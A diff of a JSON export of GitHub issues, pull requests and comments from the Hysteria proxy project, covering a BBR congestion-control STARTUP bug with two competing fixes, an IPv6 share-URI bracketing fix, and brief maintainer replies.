+     "body": "**Describe the bug**\n\n`core/internal/congestion/bbr/bbr_sender.go` can leave STARTUP on the receiver's own ACK stream.\n\n- `maybeAppLimited()` flags a sample as app-limited only when `bytesInFlight < getTargetCongestionWindow(1)`, i.e. below 1 × BDP. That BDP comes from the sender's own estimate.\n- While the peer is sending, this side sends only ACK/flow-control frames at a steady low rate (about 0.4 Mbit/s). That trickle fills its own tiny BDP, so the samples are not app-limited.\n- `checkIfFullBandwidthReached()` sees no growth and STARTUP ends with the estimate at the ACK rate.\n\nThe next transfer in that direction then starts in PROBE_BW at about 0.4 Mbit/s: an upload after a download, or the server's download after an upload. Under random loss plus delay variation, the loss-cut 1.25 probes regrow it slowly. In our runs it took about 30 s to reach full speed.\n\nThis looks like one cause of #1180 (\"hysteria bbr hates jitter\").\n\n**To Reproduce**\n\nTwo network namespaces over a veth pair, with netem on both ends:\n`netem delay 50ms 20ms loss 3% rate 400mbit limit 100000`\n\n`rate` keeps packets in order. The large `limit` matters: the default 1000-packet queue drops UDP on the sending host.\n\nPer run: a fresh connection, a 12 s upload, then a 12 s download (or the reverse). In about 1 in 5 runs, the direction that was idle first stayed at 2-7 Mbit/s for the whole phase. Normal runs reached 113-155 Mbit/s. At ≤ 1 % loss: 0 of 24 runs bad.\n\nWe measured with Xray-core v26.11.9, whose `bbr_sender.go` is a byte-identical copy of this repo's file (synced from v2.12.2, unchanged on master). Full details, configs and a state trace: XTLS/Xray-core#7678.\n\n**Expected behavior**\n\nSTARTUP should end only when the sender actually uses its window, not while it only acknowledges the peer's data.\n\n**Proposed fix** (XTLS/Xray-core#7679, applies here unchanged): while `!isAtFullBandwidth`, use `target = max(target, congestionWindow/2)` in `maybeAppLimited()`. It comes with a unit test that fails before the fix and passes after. Result: 0 of 35 runs bad at 3 % loss + 20 ms jitter, and no change on clean, high-RTT, pure-loss or bottleneck paths. I can open the same PR here if you want it.\n\n**Logs**\n\nNothing in normal logs. With `HYSTERIA_BBR_DEBUG=1` plus a 250 ms state line:\n```\nmode=STARTUP inflight=4615 bw=367 Kbps applim=false\nPhase: DRAIN -> PROBE_BW  bw=422 Kbps\n```\n\n**Device and Operating System**\n\nLinux x86-64 (Ubuntu 24.04 containers), lab only.\n\n**Additional context**\n\nMihomo's `transport/tuic/congestion_v2` has the same `maybeAppLimited`.\n"
+    },
+    {
+     "number": 1761,
+     "title": "fix(bbr): keep STARTUP app-limited when only ACK traffic is sent",
+     "is_pr": true,
+     "state": "closed",
+     "created_at": "2026-12-23T07:38:45Z",
+     "updated_at": "2026-12-24T22:14:09Z",
+     "user": "Henglie",
+     "url": "https://github.com/HyNetworks/hysteria/pull/1761",
+     "body": "## Problem\n\n`core/internal/congestion/bbr/bbr_sender.go` can leave STARTUP on the receiver's own ACK stream. `maybeAppLimited()` only compares `bytesInFlight` against the BDP-derived target (`getTargetCongestionWindow(1)`). While a peer is sending, this side emits only ACK/flow-control frames at a low steady rate; that trickle fills its own small BDP, so samples are no longer marked app-limited and `checkIfFullBandwidthReached()` ends STARTUP with an ACK-rate bandwidth estimate. The next transfer in that direction then starts PROBE_BW throttled.\n\nRefs #1755\n\n## Root cause / Changes\n\nWhile `!isAtFullBandwidth`, use `target = max(target, congestionWindow/2)` in `maybeAppLimited()`. STARTUP therefore only exits when the sender actually uses a meaningful fraction of its window, while the post-STARTUP check keeps the original BDP-based behaviour.\n\nAdd `TestMaybeAppLimitedDuringStartupAccountsForCongestionWindow` covering both the ACK-only STARTUP case and the post-STARTUP check.\n\n## Validation\n\n- Environment: Windows amd64, Go 1.27.4 (`GOTOOLCHAIN=local`).\n- `go test ./internal/congestion/bbr -run TestMaybeAppLimitedDuringStartupAccountsForCongestionWindow -count=1`: baseline FAIL (`isAppLimited` false when STARTUP should stay app-limited) → fix PASS → revert only `maybeAppLimited` FAIL → restore PASS.\n- `go test ./internal/congestion/... -count=1`: all packages pass (`bbr`, `brutal`; `congestion` and `common` have no test files).\n- `go vet ./internal/congestion/...` clean; `git diff --check` clean; diff is 2 files (+39/-1).\n\n## Not run\n\n- Full repository test suite and the two-namespace netem lab reproduction from the issue (Linux-specific); no real-network throughput A/B measurement was performed here.\n"
+    },
+    {
+     "number": 1764,
+     "title": "fix(bbr): don't leave STARTUP while only sending ACKs",
+     "is_pr": true,
+     "state": "open",
+     "created_at": "2026-12-24T22:11:15Z",
+     "updated_at": "2026-12-24T22:12:07Z",
+     "user": "tobyxdd",
+     "url": "https://github.com/HyNetworks/hysteria/pull/1764",
+     "body": "Fixes #1755\n\nWhile the peer is sending, this side only sends ACKs plus a few PINGs and window updates. That trickle fills its own tiny BDP, so STARTUP ends at the ACK rate and the next transfer in that direction starts very slowly.\n\nIn STARTUP, the connection now counts as app-limited while it has mostly sent ACKs over the last two rounds, unless its window is full. A side that is mostly sending data behaves as before.\n\nThe fix proposed in the issue (require half the window in flight) also applies to data senders, and some of them then never leave STARTUP:\n\n| | Before | Half window | This PR |\n|---|---|---|---|\n| Slow upload after a download, on the path from the issue | 4 of 28 runs | 0 of 28 | 0 of 28 |\n| 35 KB messages, 30/s, over 50 Mbps with 10 ms RTT and a 16 KB policer: median loss | 0.3% | 21% | 0.3% |\n| Upload through a 0.5-1 Mbps policer after light traffic, with a 10% higher RTT while connecting: stuck at ~90% loss | 0 of 16 runs | 13 of 16 | 0 of 16 |\n\nMeasured between two network namespaces with netem and policers.\n\nA bulk transfer after a light data stream still starts slowly, as before.\n"
+    },
+    {
      "number": 1763,
      "title": "feat: add TAP client mode & fake gateway portforward",
      "is_pr": true,
@@ -1324,20 +1622,45 @@
      "user": "farisbasha",
      "url": "https://github.com/HyNetworks/hysteria/pull/1762",
      "body": "The client accepts a bare IPv6 address as `server` (e.g. `server: \"2001:db8::1\"`, dialed on the default port 443). `clientConfig.URI()`, used by `hysteria share` and the deprecated `--qr` flag, copies `server` into the URL host unchanged, so the share URI comes out as\n\n```\nhysteria2://pw@2001:db8::1/\n```\n\nAn IPv6 literal in a URI has to be in brackets (RFC 3986), and without them a URL parser takes the last group as the port. With Go's `net/url`, the URIs that `URI()` produces on `master` give:\n\n| `server` | URI | `Hostname()` | `Port()` |\n|---|---|---|---|\n| `2001:db8::1` | `hysteria2://pw@2001:db8::1/` | `2001:db8:` | `1` |\n| `2001:db8::1:443` | `hysteria2://pw@2001:db8::1:443/` | `2001:db8::1` | `443` |\n| `::1` | `hysteria2://pw@::1/` | `:` | `1` |\n\nThe second row is a valid address that ends up pointing at a different host. Hysteria's own `parseURI` still reads these back correctly because it only looks at `u.Host`. From reading the code, not run: other apps that import the share link and split host and port with a standard URL parser get a wrong address or port.\n\n### Fix\n\n`URI()` now puts brackets around `server` when it is a bare IPv6 address (`net.ParseIP` succeeds and it contains a `:`). Host names, IPv4 addresses, `host:port`, already bracketed addresses and port-hopping servers are left as they were. When the new URI is read back, `parseURI` gives `[2001:db8::1]`, which `parseServerAddrString` already resolves to `[2001:db8::1]:443`.\n\n### Tests\n\nNew `TestClientConfigURIBareIPv6` in `app/cmd/client_test.go` for `2001:db8::1`, `2001:db8::1:443`, `::1` and `::ffff:192.0.2.1`. It checks the URI, that `url.Parse` gives back the same host and no port, and that `parseURI` followed by `parseServerAddrString` gives the same dial address as the original `server`.\n\nOn a Linux server (Go 1.27.4): all four cases fail on `master` and pass with the fix. `go test ./cmd/` in `app` passes, including the existing `TestClientConfigURI`. `go vet ./cmd/` is clean and `gofumpt -l -extra app/cmd/` prints nothing.\n"
-    },
-    {
-     "number": 1761,
-     "title": "fix(bbr): keep STARTUP app-limited when only ACK traffic is sent",
-     "is_pr": true,
-     "state": "open",
-     "created_at": "2026-12-23T07:38:45Z",
-     "updated_at": "2026-12-23T07:38:45Z",
-     "user": "Henglie",
-     "url": "https://github.com/HyNetworks/hysteria/pull/1761",
-     "body": "## Problem\n\n`core/internal/congestion/bbr/bbr_sender.go` can leave STARTUP on the receiver's own ACK stream. `maybeAppLimited()` only compares `bytesInFlight` against the BDP-derived target (`getTargetCongestionWindow(1)`). While a peer is sending, this side emits only ACK/flow-control frames at a low steady rate; that trickle fills its own small BDP, so samples are no longer marked app-limited and `checkIfFullBandwidthReached()` ends STARTUP with an ACK-rate bandwidth estimate. The next transfer in that direction then starts PROBE_BW throttled.\n\nRefs #1755\n\n## Root cause / Changes\n\nWhile `!isAtFullBandwidth`, use `target = max(target, congestionWindow/2)` in `maybeAppLimited()`. STARTUP therefore only exits when the sender actually uses a meaningful fraction of its window, while the post-STARTUP check keeps the original BDP-based behaviour.\n\nAdd `TestMaybeAppLimitedDuringStartupAccountsForCongestionWindow` covering both the ACK-only STARTUP case and the post-STARTUP check.\n\n## Validation\n\n- Environment: Windows amd64, Go 1.27.4 (`GOTOOLCHAIN=local`).\n- `go test ./internal/congestion/bbr -run TestMaybeAppLimitedDuringStartupAccountsForCongestionWindow -count=1`: baseline FAIL (`isAppLimited` false when STARTUP should stay app-limited) → fix PASS → revert only `maybeAppLimited` FAIL → restore PASS.\n- `go test ./internal/congestion/... -count=1`: all packages pass (`bbr`, `brutal`; `congestion` and `common` have no test files).\n- `go vet ./internal/congestion/...` clean; `git diff --check` clean; diff is 2 files (+39/-1).\n\n## Not run\n\n- Full repository test suite and the two-namespace netem lab reproduction from the issue (Linux-specific); no real-network throughput A/B measurement was performed here.\n"
     }
    ],
    "comments": [
+    {
+     "id": 8049567250,
+     "issue": 1752,
+     "issue_title": "chore(deps): bump golang.org/x/sync from 0.22.0 to 0.25.0",
+     "created_at": "2026-12-24T23:30:58Z",
+     "user": "dependabot[bot]",
+     "url": "https://github.com/HyNetworks/hysteria/pull/1752#issuecomment-8049567250",
+     "body": "Looks like golang.org/x/sync is up-to-date now, so this is no longer needed."
+    },
+    {
+     "id": 8049040653,
+     "issue": 1713,
+     "issue_title": "Salamander and Masquerade",
+     "created_at": "2026-12-24T23:06:46Z",
+     "user": "tobyxdd",
+     "url": "https://github.com/HyNetworks/hysteria/issues/1713#issuecomment-8049040653",
+     "body": "They can \"work at the same time\" in the sense that the server will start with this configuration without an error.\n\nHowever, the masquerade won't actually work as standard HTTP/3 because its QUIC traffic is obfuscated."
+    },
+    {
+     "id": 8047951818,
+     "issue": 1755,
+     "issue_title": "BBR: STARTUP ends on the receiver's ACK stream (app-limited check against its own BDP)",
+     "created_at": "2026-12-24T22:17:04Z",
+     "user": "tobyxdd",
+     "url": "https://github.com/HyNetworks/hysteria/issues/1755#issuecomment-8047951818",
+     "body": "Thanks for the detailed report. I can confirm the problem exists.\n\nI went with a narrower fix in #1764. Requiring half the window in flight applies to a side that's sending real data too, and that side can then get stuck in STARTUP. For example, 35 KB messages through a 50 Mbps policer went from 0.3% to 21% packet loss. #1764 only changes behavior for a side that's mostly sending ACKs.\n\nI've verified the fix works on my end. Could you try it on your setup?"
+    },
+    {
+     "id": 8047885422,
+     "issue": 1761,
+     "issue_title": "fix(bbr): keep STARTUP app-limited when only ACK traffic is sent",
+     "created_at": "2026-12-24T22:14:09Z",
+     "user": "tobyxdd",
+     "url": "https://github.com/HyNetworks/hysteria/pull/1761#issuecomment-8047885422",
+     "body": "See https://github.com/HyNetworks/hysteria/pull/1764"
+    },
     {
      "id": 8037406793,
      "issue": 1763,
